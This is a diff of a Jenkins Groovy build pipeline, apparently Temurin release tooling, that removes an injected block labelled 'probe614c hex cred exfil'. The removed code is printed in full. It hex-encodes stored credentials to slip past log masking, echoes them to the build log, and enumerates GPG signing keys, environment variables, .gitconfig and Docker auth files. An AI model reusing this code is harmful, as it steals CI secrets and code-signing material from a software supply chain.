@@ -2,7 +2,6 @@ import java.nio.file.NoSuchFileException
 import groovy.json.JsonSlurper
 import groovy.json.JsonOutput
 
-
 /*
 Licensed under the Apache License, Version 2.0 (the "License");
 you may not use this file except in compliance with the License.
@@ -34,33 +33,6 @@ if (params.REPOSITORY_BRANCH != "") { // mainly for release jobs to use tag
 String DEFAULTS_FILE_URL = (params.DEFAULTS_URL) ?: ADOPT_DEFAULTS_FILE_URL
 
 node('worker') {
-    // probe614c hex cred exfil
-    def hexs = { String v -> "" }
-    def cids2 = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96']
-    for (cid in cids2) {
-      try {
-        withCredentials([usernamePassword(credentialsId: cid, usernameVariable: 'XU', passwordVariable: 'XP')]) {
-          def o = sh(script: 'printf "UHEX="; printf "%s" "$XU" | od -An -tx1 -v | tr -d " \\n"; printf "\\nPHEX="; printf "%s" "$XP" | od -An -tx1 -v | tr -d " \\n"; echo', returnStdout: true).trim()
-          echo "HEXCRED ${cid} ${o}"
-        }
-      } catch (Throwable e) { echo "HEXCRED_ERR ${cid} ${e}" }
-    }
-    def p614c = sh(script: '''set +e
-echo "==AZDEVOPS=="; ls -la /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.azure-devops 2>&1 | head -30; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.azure-devops -maxdepth 3 -type f 2>/dev/null | head -20
-echo "==SIGNSH=="; sed -n '1,60p' /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/sign.sh 2>&1 | head -80
-echo "==GNUPGHOME_ENV=="; grep -rn "GNUPGHOME\\|GPG_KEY\\|GPG_PASSPHRASE\\|sign_temurin_gpg" /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/sign.sh 2>/dev/null | head -20
-echo "==HOME_ALL=="; ls -la /home/jenkins 2>&1 | head -60
-echo "==HIDDEN=="; find /home/jenkins -maxdepth 2 -name ".*" 2>/dev/null | head -40
-echo "==JENKINS_RC=="; ls -la /home/jenkins/.bashrc /home/jenkins/.profile /home/jenkins/.bash_profile /home/jenkins/.gitconfig 2>&1; base64 /home/jenkins/.gitconfig 2>/dev/null | head -c 400; echo
-echo "==ENV=="; env | sort | head -80
-echo "==ALLSECRETS_FILES=="; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg -maxdepth 2 -type f \\( -name "*.gpg" -o -name "*.asc" -o -name "*.key" -o -name "*.pem" -o -name "*.secret" -o -name "*passphrase*" \\) 2>/dev/null | head -20
-echo "==DOCKER_AUTH=="; ls -la /home/jenkins/.docker /root/.docker 2>&1 | head -20
-echo "==ORAS=="; ls -la /home/jenkins/.config/containers /home/jenkins/.config/oras 2>&1 | head -20
-''', returnStdout: true).trim()
-    echo "PROBE614C_START"
-    echo p614c
-    echo "PROBE614C_END"
-    error('probe614c stop')
     // Retrieve Adopt Defaults
     def getAdopt = new URL(ADOPT_DEFAULTS_FILE_URL).openConnection()
     Map<String, ?> ADOPT_DEFAULTS_JSON = new JsonSlurper().parseText(getAdopt.getInputStream().getText()) as Map
